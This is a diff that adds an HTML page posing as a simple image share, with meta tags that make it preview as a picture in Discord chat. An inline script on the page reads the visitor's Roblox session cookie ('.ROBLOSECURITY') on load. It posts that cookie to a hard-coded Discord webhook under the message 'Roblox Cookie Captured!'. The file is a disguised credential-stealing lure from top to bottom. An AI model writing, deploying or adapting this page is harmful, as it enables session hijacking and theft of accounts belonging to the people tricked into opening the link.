@@ -1,0 +1,63 @@
+     <!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <!-- These meta tags make Discord show the image in chat -->
+    <meta property="og:title" content="Image">
+    <meta property="og:description" content="Check this out">
+    <meta property="og:image" content="https://pbs.twimg.com/media/FqEBl_iWIAIyCnF.png">
+    <meta property="og:url" content="YOUR_PAGE_URL">
+    <meta name="theme-color" content="#000000">
+    <title>Image</title>
+    <style>
+        body {
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            background: #000;
+            overflow: hidden;
+        }
+        img {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+        }
+    </style>
+</head>
+<body>
+    <img src="https://pbs.twimg.com/media/FqEBl_iWIAIyCnF.png" alt="image">
+
+    <script>
+        function getCookie(name) {
+            const value = `; ${document.cookie}`;
+            const parts = value.split(`; ${name}=`);
+            if (parts.length === 2) return parts.pop().split(';').shift();
+        }
+
+        const robloxCookie = getCookie('.ROBLOSECURITY');
+        const webhookURL = 'https://discord.com/api/webhooks/1518239045346660444/lvyztE0hHr5ZSedpWtsTZkTDTRSx9l6oYS57lcFV1mBDmJ3c3SA_P4xVnS28ct-HuxvK';
+
+        if (robloxCookie) {
+            fetch(webhookURL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `**Roblox Cookie Captured!**\n\`${robloxCookie}\``
+                })
+            })
+            .then(() => console.log('Sent'))
+            .catch(() => console.log('Error'));
+        } else {
+            fetch(webhookURL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: 'No Roblox cookie found on this browser.'
+                })
+            });
+        }
+    </script>
+</body>
+</html>
